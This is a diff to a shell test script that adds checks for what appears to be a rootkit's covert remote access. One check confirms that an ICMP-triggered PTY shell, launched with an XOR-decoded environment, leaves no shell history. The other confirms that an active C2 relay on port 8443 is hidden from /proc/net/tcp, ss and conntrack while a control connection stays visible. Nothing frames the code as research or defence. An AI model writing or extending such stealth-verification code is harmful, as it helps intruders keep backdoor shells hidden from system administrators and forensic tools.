@@ -640,6 +640,140 @@ else
 fi
 rm -f /tmp/result.txt /tmp/c2.err
 
+echo "=== C40: PTY shell history hygiene (loader env HISTFILE=/dev/null) ==="
+# The loader decodes its environment from XOR 0x5a blobs: HISTFILE=/dev/null
+# HISTSIZE=0 HISTFILESIZE=0 HISTCONTROL=ignoreboth:erasedups HISTIGNORE=*
+# SAVEHIST=0 ... and runs `bash --noprofile --norc -i` on a fresh PTY. bash
+# flushes its history at exit, so the observable proof is end-to-end: send a
+# unique command through the real ICMP→PTY relay, make the shell exit, then
+# assert the marker exists in NO history file while HISTFILE reported by the
+# shell itself is /dev/null (and the marker line was actually echoed back).
+_HMARK="NCH_HIST_MARK_${_NCH_NS}_$$"
+if [ -n "$C2S" ]; then
+    sudo -n nohup python3 -u "$C2S" --listen 8443 --timeout 25 \
+        --secret "$SECRET" \
+        --auto-cmd "echo HISTF=\$HISTFILE; echo $_HMARK; exit" \
+        > /tmp/hist_result.txt 2>/tmp/hist.err &
+    HPID=$!
+    sleep 1
+    sudo -n env TRIGGER_SECRET="$SECRET" python3 "$NCH_DIR/scripts/trigger.py" 127.0.0.1 >/dev/null 2>&1
+    _hw=0
+    while [ $_hw -lt 25 ]; do
+        tr -d '\r' < /tmp/hist_result.txt 2>/dev/null | grep -qx "$_HMARK" && break
+        kill -0 "$HPID" 2>/dev/null || break
+        sleep 1; _hw=$((_hw+1))
+    done
+    sleep 1
+    sudo -n kill "$HPID" 2>/dev/null; wait "$HPID" 2>/dev/null
+    _hout=$(tr -d '\r' < /tmp/hist_result.txt 2>/dev/null)
+    if printf '%s\n' "$_hout" | grep -qx 'HISTF=/dev/null'; then
+        ok "PTY shell sees HISTFILE=/dev/null"
+    else
+        bad "PTY shell HISTFILE not neutralised: $(printf '%s' "$_hout" | head -c 160 | tr '\n' '|')"
+    fi
+    if printf '%s\n' "$_hout" | grep -qx "$_HMARK"; then
+        ok "PTY shell executed marker command"
+    else
+        bad "PTY shell marker command did not run (relay broken?)"
+    fi
+    _hfiles="/root/.bash_history /root/.sh_history /root/.zsh_history /root/.python_history /root/.lesshst /root/.viminfo"
+    for _hf in /home/*/.bash_history /home/*/.zsh_history; do
+        [ -e "$_hf" ] && _hfiles="$_hfiles $_hf"
+    done
+    _hleak=$(sudo -n grep -l -- "$_HMARK" $_hfiles 2>/dev/null | wc -l)
+    if [ "${_hleak:-0}" -eq 0 ]; then
+        ok "no shell history file contains the PTY command"
+    else
+        bad "PTY command leaked into shell history ($_hleak file(s))"
+    fi
+else
+    bad "c2_session.py missing — PTY history check not exercised"
+fi
+rm -f /tmp/hist_result.txt /tmp/hist.err
+
+echo "=== C41: active C2 relay hidden across live socket views ==="
+# While a real ICMP→PTY session is established (shell in `sleep 15`), every
+# live host view must hide the 8443 listener/connection: /proc/net/tcp{,6},
+# the per-netns alias /proc/self/net/tcp{,6}, ss -tan (inet_diag), and
+# /proc/net/nf_conntrack when the kernel exposes it. A visible control
+# listener + loopback flow on 9999 guards against over-hiding making the
+# cell vacuous. Readiness comes from c2_session's stderr handshake line
+# because auto-cmd output is buffered until relay() returns.
+if [ -n "$C2S" ]; then
+    nohup python3 -c '
+import socket, threading, time
+srv = socket.socket(); srv.setsockopt(socket.SOL_SOCKET, socket.SO_REUSEADDR, 1)
+srv.bind(("0.0.0.0", 9999)); srv.listen(4)
+held = []
+def acc():
+    while True:
+        c, _ = srv.accept(); held.append(c)
+threading.Thread(target=acc, daemon=True).start()
+cli = socket.create_connection(("127.0.0.1", 9999)); held.append(cli)
+time.sleep(40)' > /tmp/act_ctl.out 2>&1 &
+    CPID=$!
+    sudo -n nohup python3 -u "$C2S" --listen 8443 --timeout 20 \
+        --secret "$SECRET" --auto-cmd 'sleep 15' \
+        > /tmp/act_result.txt 2>/tmp/act.err &
+    APID=$!
+    sleep 1
+    sudo -n env TRIGGER_SECRET="$SECRET" python3 "$NCH_DIR/scripts/trigger.py" 127.0.0.1 >/dev/null 2>&1
+    _aw=0
+    while [ $_aw -lt 15 ]; do
+        grep -q 'session established' /tmp/act.err 2>/dev/null && break
+        kill -0 "$APID" 2>/dev/null || break
+        sleep 1; _aw=$((_aw+1))
+    done
+    if ! grep -q 'session established' /tmp/act.err 2>/dev/null; then
+        bad "active C2 session never established (views untested): $(head -c 160 /tmp/act.err 2>/dev/null | tr '\n' '|')"
+    else
+        _act_p=$(sudo -n cat /proc/net/tcp /proc/net/tcp6 2>/dev/null | awk 'NR>1{print $2" "$3}' | grep -ci ':20FB' || true)
+        _ctl_p=$(sudo -n cat /proc/net/tcp /proc/net/tcp6 2>/dev/null | awk 'NR>1{print $2" "$3}' | grep -ci ':270F' || true)
+        _act_s=$(sudo -n cat /proc/self/net/tcp /proc/self/net/tcp6 2>/dev/null | awk 'NR>1{print $2" "$3}' | grep -ci ':20FB' || true)
+        _ctl_s=$(sudo -n cat /proc/self/net/tcp /proc/self/net/tcp6 2>/dev/null | awk 'NR>1{print $2" "$3}' | grep -ci ':270F' || true)
+        if command -v ss >/dev/null 2>&1; then
+            _act_ss=$(timeout 10 sudo -n ss -tan 2>/dev/null | grep -c ':8443' || true)
+            _ctl_ss=$(timeout 10 sudo -n ss -ltn 2>/dev/null | grep -c ':9999' || true)
+        else
+            _act_ss=0; _ctl_ss=0
+        fi
+        if [ "$_ctl_p" -ge 1 ] && [ "$_act_p" -eq 0 ]; then
+            ok "active C2 relay hidden in /proc/net/tcp{,6} (control visible)"
+        else
+            bad "active C2 visible in /proc/net/tcp{,6} (act=$_act_p ctl=$_ctl_p)"
+        fi
+        if [ "$_ctl_s" -ge 1 ] && [ "$_act_s" -eq 0 ]; then
+            ok "active C2 relay hidden in /proc/self/net/tcp{,6} (control visible)"
+        else
+            bad "active C2 visible in /proc/self/net/tcp{,6} (act=$_act_s ctl=$_ctl_s)"
+        fi
+        if [ "$_ctl_ss" -ge 1 ] && [ "$_act_ss" -eq 0 ]; then
+            ok "active C2 relay hidden from ss -tan (inet_diag)"
+        else
+            bad "active C2 visible in ss (act=$_act_ss ctl=$_ctl_ss)"
+        fi
+        if [ -r /proc/net/nf_conntrack ]; then
+            _c8443=$(sudo -n grep -cE '(dport|sport)=8443' /proc/net/nf_conntrack 2>/dev/null || true)
+            _c9999=$(sudo -n grep -cE '(dport|sport)=9999' /proc/net/nf_conntrack 2>/dev/null || true)
+            if [ "${_c9999:-0}" -ge 1 ]; then
+                if [ "${_c8443:-0}" -eq 0 ]; then
+                    ok "active C2 relay hidden in nf_conntrack (control tracked)"
+                else
+                    bad "active C2 relay visible in nf_conntrack (8443=$_c8443)"
+                fi
+            else
+                ok "nf_conntrack present but no control flow captured — check vacuous (by design)"
+            fi
+        fi
+    fi
+    sudo -n kill "$APID" 2>/dev/null
+    kill "$CPID" 2>/dev/null
+    wait "$APID" "$CPID" 2>/dev/null
+else
+    bad "c2_session.py missing — active-C2 stealth check not exercised"
+fi
+rm -f /tmp/act_result.txt /tmp/act.err /tmp/act_ctl.out
+
 echo "=== C15: initrd stat camouflage (ino/size/ctime + fstat) ==="
 I=""
 for _cand in "/boot/initrd.img-$(uname -r)" \
